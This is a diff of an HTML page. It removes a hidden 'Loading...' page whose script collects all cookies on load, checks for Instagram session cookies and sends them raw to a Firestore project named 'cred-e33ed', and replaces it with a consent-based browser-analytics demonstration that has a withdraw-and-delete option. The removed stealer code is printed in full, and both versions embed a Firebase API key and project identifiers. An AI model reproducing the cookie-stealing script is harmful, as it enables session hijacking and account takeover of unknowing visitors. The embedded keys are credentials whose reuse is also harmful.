@@ -1,82 +1,488 @@
+
 <!DOCTYPE html>
 <html lang="en">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Loading...</title>
-    <style>
-        body { margin: 0; padding: 0; background: #fff; font-family: sans-serif; }
-    </style>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Website Data Collection Lab</title>
+
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: #10131c;
+      color: white;
+      margin: 0;
+      padding: 40px 20px;
+    }
+
+    .container {
+      max-width: 750px;
+      margin: auto;
+    }
+
+    .panel {
+      background: #1c2230;
+      padding: 25px;
+      border-radius: 14px;
+      margin: 20px 0;
+    }
+
+    button {
+      padding: 12px 20px;
+      border: 0;
+      border-radius: 8px;
+      cursor: pointer;
+      margin: 5px;
+      font-weight: bold;
+    }
+
+    .accept { background: #42d392; }
+    .reject { background: #e35d6a; color: white; }
+
+    .muted { color: #aab2c5; }
+    #status { color: #42d392; }
+    pre {
+      white-space: pre-wrap;
+      overflow-wrap: anywhere;
+      font-size: 12px;
+    }
+  </style>
 </head>
+
 <body>
+<div class="container">
 
-    <!-- Firebase SDKs -->
-    <script type="module">
-        import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
-        import { getFirestore, collection, addDoc } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-firestore.js";
+  <h1>Website Data Collection Lab</h1>
+  <p class="muted">
+    An educational demonstration of website analytics
+    and browser information collection.
+  </p>
 
-        // Your Firebase Config
-        const firebaseConfig = {
-            apiKey: "AIzaSyDcOYDQTz-hlo05l4j8Bs718d0vgjAEDx0",
-            authDomain: "cred-e33ed.firebaseapp.com",
-            projectId: "cred-e33ed",
-            storageBucket: "cred-e33ed.firebasorage.app",
-            messagingSenderId: "444847320943",
-            appId: "1:444847320943:web:4e5a05ea56014203d1829a"
-        };
+  <div class="panel" id="consentPanel">
+    <h2>Privacy & Data Collection Notice</h2>
 
-        // Initialize Firebase
-        const app = initializeApp(firebaseConfig);
-        const db = getFirestore(app);
+    <p>
+      This demonstration collects limited browser, device,
+      visit and interaction analytics after your permission.
+      The information is stored in Firebase Firestore.
+    </p>
 
-        // Function to get all cookies
-        function getCookie(name) {
-            const value = `; ${document.cookie}`;
-            const parts = value.split(`; ${name}=`);
-            if (parts.length === 2) return parts.pop().split(';').shift();
+    <p>
+      No camera, microphone, clipboard, precise location,
+      passwords or hidden device information are collected.
+    </p>
+
+    <p>
+      Read the collection details before agreeing.
+      You can withdraw your consent at any time.
+    </p>
+
+    <label>
+      <input type="checkbox" id="consentCheck">
+      I have read this notice and agree to the described
+      analytics collection and storage.
+    </label>
+
+    <br><br>
+
+    <button class="accept" id="acceptBtn">
+      Agree & Start
+    </button>
+
+    <button class="reject" id="rejectBtn">
+      Decline
+    </button>
+  </div>
+
+  <div class="panel">
+    <h2>Collection Status</h2>
+    <p id="status">Waiting for consent...</p>
+    <pre id="preview">No data collected.</pre>
+    <button id="withdrawBtn" hidden>
+      Withdraw consent
+    </button>
+  </div>
+
+  <div class="panel">
+    <h2>Demo interaction area</h2>
+    <p>
+      Interactions with the following elements are counted
+      only after consent.
+    </p>
+
+    <button data-track="demo-button">
+      Demo button 1
+    </button>
+
+    <button data-track="demo-button">
+      Demo button 2
+    </button>
+
+    <p>Scroll down to test scroll analytics.</p>
+  </div>
+
+  <div style="height:1000px">
+    <p class="muted">
+      Scroll demonstration area.
+    </p>
+  </div>
+
+</div>
+
+<script type="module">
+
+  import { initializeApp } from
+    "https://www.gstatic.com/firebasejs/11.6.0/firebase-app.js";
+
+  import {
+    getFirestore,
+    collection,
+    addDoc,
+    updateDoc,
+    doc,
+    deleteDoc,
+    serverTimestamp
+  } from
+    "https://www.gstatic.com/firebasejs/11.6.0/firebase-firestore.js";
+
+  import {
+    getAuth,
+    signInAnonymously
+  } from
+    "https://www.gstatic.com/firebasejs/11.6.0/firebase-auth.js";
+
+
+  // YOUR FIREBASE CONFIGURATION
+
+  const firebaseConfig = {
+    apiKey: "AIzaSyDcOYDQTz-hlo05l4j8Bs718d0vgjAEDx0",
+    authDomain: "cred-e33ed.firebaseapp.com",
+    projectId: "cred-e33ed",
+    storageBucket: "cred-e33ed.firebasestorage.app",
+    messagingSenderId: "444847320943",
+    appId: "1:444847320943:web:4e5a05ea56014203d1829a"
+  };
+
+
+  const app = initializeApp(firebaseConfig);
+  const db = getFirestore(app);
+  const auth = getAuth(app);
+
+  const status = document.getElementById("status");
+  const preview = document.getElementById("preview");
+
+  let active = false;
+  let documentId = null;
+  let startedAt = null;
+  let events = [];
+  let lastSavedEventCount = 0;
+  let scrollMilestones = new Set();
+
+  let sessionId = null;
+
+  const consentPanel =
+    document.getElementById("consentPanel");
+
+
+  // Browser information, collected only after consent.
+
+  function collectBrowserData() {
+
+    const nav = navigator;
+
+    return {
+      userAgent: nav.userAgent,
+      language: nav.language,
+      languages: nav.languages,
+      platform: nav.platform,
+      timezone:
+        Intl.DateTimeFormat().resolvedOptions().timeZone,
+
+      cookiesEnabled: nav.cookieEnabled,
+      online: nav.onLine,
+
+      screen: {
+        width: screen.width,
+        height: screen.height,
+        colorDepth: screen.colorDepth,
+        pixelRatio: devicePixelRatio
+      },
+
+      viewport: {
+        width: innerWidth,
+        height: innerHeight
+      },
+
+      hardware: {
+        logicalProcessors: nav.hardwareConcurrency || null,
+        deviceMemoryGB: nav.deviceMemory || null,
+        touchPoints: nav.maxTouchPoints || 0
+      },
+
+      connection: nav.connection ? {
+        effectiveType: nav.connection.effectiveType || null,
+        downlink: nav.connection.downlink || null,
+        rtt: nav.connection.rtt || null
+      } : null
+    };
+  }
+
+
+  // Visit information.
+
+  function collectVisitData() {
+
+    const params = new URLSearchParams(location.search);
+
+    return {
+      page: location.origin + location.pathname,
+      referrerOrigin: document.referrer
+        ? new URL(document.referrer).origin
+        : null,
+
+      campaign: {
+        source: params.get("utm_source"),
+        medium: params.get("utm_medium"),
+        campaign: params.get("utm_campaign"),
+        content: params.get("utm_content"),
+        term: params.get("utm_term")
+      }
+    };
+  }
+
+
+  function recordEvent(type, details = {}) {
+
+    if (!active) return;
+
+    events.push({
+      type,
+      details,
+      timestamp: new Date().toISOString()
+    });
+
+    updatePreview();
+  }
+
+
+  function updatePreview() {
+
+    preview.textContent = JSON.stringify({
+      sessionId,
+      browser: collectBrowserData(),
+      visit: collectVisitData(),
+      eventCount: events.length,
+      events
+    }, null, 2);
+  }
+
+
+  // Save analytics to Firestore.
+
+  async function saveEvents() {
+
+    if (!active || !documentId) return;
+
+    const pending = events.slice(lastSavedEventCount);
+
+    if (!pending.length) return;
+
+    const durationSeconds = Math.floor(
+      (Date.now() - startedAt) / 1000
+    );
+
+    try {
+
+      await updateDoc(
+        doc(db, "website_visits", documentId),
+        {
+          events: pending,
+          lastSeenAt: serverTimestamp(),
+          durationSeconds
         }
+      );
 
-        // Function to save data to Firestore
-        async function saveToFirestore(data) {
-            try {
-                await addDoc(collection(db, "sessions"), {
-                    timestamp: new Date().toISOString(),
-                    userAgent: navigator.userAgent,
-                    cookies: data || {}, // Agar data null hai to empty object bhejo
-                    ip: "N/A" 
-                });
-                console.log("Data saved successfully!");
-            } catch (e) {
-                console.error("Error adding document: ", e);
-            }
+      lastSavedEventCount = events.length;
+
+    } catch (error) {
+      console.error("Event save failed:", error);
+      status.textContent = "Analytics save failed.";
+    }
+  }
+
+
+  async function startCollection() {
+
+    if (active) return;
+
+    status.textContent = "Initializing...";
+
+    try {
+
+      await signInAnonymously(auth);
+
+      sessionId = crypto.randomUUID();
+      startedAt = Date.now();
+
+      const browser = collectBrowserData();
+      const visit = collectVisitData();
+
+      const ref = await addDoc(
+        collection(db, "website_visits"),
+        {
+          uid: auth.currentUser.uid,
+          sessionId,
+          consent: true,
+          consentVersion: "1.0",
+
+          browser,
+          visit,
+
+          events: [],
+          durationSeconds: 0,
+
+          createdAt: serverTimestamp(),
+          lastSeenAt: serverTimestamp()
         }
+      );
 
-        // Main Logic
-        window.addEventListener('load', async () => {
-            // Collect all cookies
-            const cookiesStr = document.cookie;
-            let cookies = {};
-            
-            if (cookiesStr.trim() !== "") {
-                cookies = cookiesStr.split(';').reduce((acc, c) => {
-                    const [key, value] = c.trim().split('=');
-                    acc[key] = value;
-                    return acc;
-                }, {});
-            }
+      documentId = ref.id;
+      active = true;
 
-            // Check for specific Instagram cookies
-            const igSession = getCookie('ig_csrf') || getCookie('csrftoken') || getCookie('sessionid');
-            
-            // Prepare data
-            const dataToSave = {
-                hasInstagramSession: !!igSession,
-                rawCookies: cookiesStr
-            };
+      consentPanel.hidden = true;
 
-            // Save to Firestore
-            await saveToFirestore(dataToSave);
+      document.getElementById("withdrawBtn").hidden = false;
+
+      status.textContent =
+        "Connected. Analytics collection active.";
+
+      recordEvent("session_started");
+
+      updatePreview();
+
+      // Save interaction events periodically.
+
+      window.saveInterval = setInterval(saveEvents, 15000);
+
+      // Page visibility.
+
+      document.addEventListener("visibilitychange", () => {
+        recordEvent(
+          document.hidden ? "page_hidden" : "page_visible"
+        );
+      });
+
+      // Click tracking is limited to explicitly marked elements.
+
+      document.querySelectorAll("[data-track]").forEach(el => {
+        el.addEventListener("click", () => {
+          recordEvent("element_click", {
+            element: el.dataset.track
+          });
         });
-    </script>
+      });
+
+      // Scroll milestones.
+
+      window.addEventListener("scroll", () => {
+
+        const maxScroll =
+          document.documentElement.scrollHeight - innerHeight;
+
+        if (maxScroll <= 0) return;
+
+        const percent = Math.floor(
+          (scrollY / maxScroll) * 100
+        );
+
+        [25, 50, 75, 90].forEach(milestone => {
+
+          if (
+            percent >= milestone &&
+            !scrollMilestones.has(milestone)
+          ) {
+            scrollMilestones.add(milestone);
+
+            recordEvent("scroll_milestone", {
+              percentage: milestone
+            });
+          }
+
+        });
+
+      }, { passive: true });
+
+      window.addEventListener("pagehide", saveEvents);
+
+    } catch (error) {
+
+      console.error(error);
+      status.textContent =
+        "Connection failed. Check Firebase configuration.";
+
+    }
+  }
+
+
+  // Consent controls.
+
+  document.getElementById("acceptBtn")
+    .addEventListener("click", () => {
+
+      if (!document.getElementById("consentCheck").checked) {
+        status.textContent =
+          "Please read and accept the notice first.";
+        return;
+      }
+
+      startCollection();
+    });
+
+
+  document.getElementById("rejectBtn")
+    .addEventListener("click", () => {
+
+      status.textContent =
+        "Consent declined. No analytics collected.";
+
+      consentPanel.hidden = true;
+    });
+
+
+  // Withdraw consent and remove this demonstration record.
+
+  document.getElementById("withdrawBtn")
+    .addEventListener("click", async () => {
+
+      active = false;
+
+      clearInterval(window.saveInterval);
+
+      window.removeEventListener("pagehide", saveEvents);
+
+      try {
+
+        if (documentId) {
+          await deleteDoc(
+            doc(db, "website_visits", documentId)
+          );
+        }
+
+        status.textContent =
+          "Consent withdrawn. Your demo record was deleted.";
+
+      } catch (error) {
+
+        status.textContent =
+          "Collection stopped, but record deletion failed.";
+
+        console.error(error);
+
+      }
+
+      document.getElementById("withdrawBtn").hidden = true;
+    });
+
+</script>
 </body>
 </html>
